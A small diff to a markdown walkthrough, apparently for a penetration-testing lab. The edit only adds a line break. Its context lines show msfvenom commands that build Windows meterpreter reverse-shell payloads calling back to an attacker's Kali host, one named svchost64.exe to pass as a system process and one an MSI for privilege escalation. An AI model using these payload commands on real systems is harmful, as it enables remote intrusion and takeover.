@@ -59,7 +59,8 @@ Windows IP: 10.0.17.56<br>
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT-f exe > svchost64.exe
 msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=PORT-f msi > elevate.msi
 ```
-PORT=your port of choice, probably 4444
+PORT=your port of choice, probably 4444<br>
+
 Set up another connection and curl the files:<br>
 KALI:<br>
 ```
